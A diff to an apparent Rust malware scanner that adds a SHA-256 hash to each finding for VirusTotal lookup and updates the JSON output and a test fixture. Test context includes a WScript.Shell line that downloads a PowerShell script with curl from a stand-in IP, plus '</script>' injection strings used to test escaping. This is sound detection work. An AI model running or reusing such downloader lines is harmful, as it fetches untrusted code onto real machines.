@@ -335,6 +335,8 @@ struct Finding {
     /// Network calls the script made in the sandbox, with what it sent.
     network: Vec<String>,
     touched: Vec<&'static str>,
+    /// SHA-256 of the file itself (top-level files only), so it can be looked up on VirusTotal.
+    hash: String,
 }
 
 impl Finding {
@@ -480,6 +482,13 @@ fn main() {
                     if !hits.is_empty() && !hits.iter().any(|f| f.reasons.iter().any(|r| r.1 == KNOWN)) && local::lists().allows(&hits[0].path) {
                         hits.clear();
                     }
+                    // The hash lets the person look the file up on VirusTotal. Only the file itself, not what is inside it,
+                    // and not huge files, where reading it all would cost more than it is worth.
+                    if hits.iter().any(|f| f.inside.is_empty()) {
+                        if let Some(hex) = fs::metadata(path).ok().filter(|m| m.len() <= 64 << 20).and_then(|_| fs::read(path).ok()).and_then(|b| decrypt::sha256(&b)).map(|h| local::hex(&h)) {
+                            hits.iter_mut().filter(|f| f.inside.is_empty()).for_each(|f| f.hash = hex.clone());
+                        }
+                    }
                     if live {
                         // Path, score and details, split by characters no Windows path can contain.
                         hits.iter().for_each(|f| println!("!{}|{}|{}", f.path.display(), f.score, finding_json(f)));
@@ -542,7 +551,7 @@ fn techniques_json() -> String {
 fn finding_json(f: &Finding) -> String {
     let list = |items: Vec<String>| format!("[{}]", items.join(","));
     format!(
-        r#"{{"path":{},"inside":{},"score":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{}}}"#,
+        r#"{{"path":{},"inside":{},"score":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{},"hash":{}}}"#,
         json_str(&f.path.display().to_string()),
         json_str(&f.inside),
         f.score,
@@ -554,6 +563,7 @@ fn finding_json(f: &Finding) -> String {
         list(f.indicators.iter().map(|i| json_str(i)).collect()),
         list(f.network.iter().map(|n| json_str(n)).collect()),
         list(f.touched.iter().map(|t| json_str(t)).collect()),
+        json_str(&f.hash),
     )
 }
 
@@ -1893,6 +1903,7 @@ new ActiveXObject('WScript.Shell').Run('curl -o a.ps1 http://203.0.113.7/a.ps1')
             indicators: vec!["hxxp://x</script>".into()],
             network: vec!["</script>".into()],
             touched: vec!["</script>"],
+            hash: String::new(),
         };
         let html = dashboard(&[PathBuf::from("C:\\")], 1, 1, Duration::from_secs(1), &[evil]);
         let template = template();
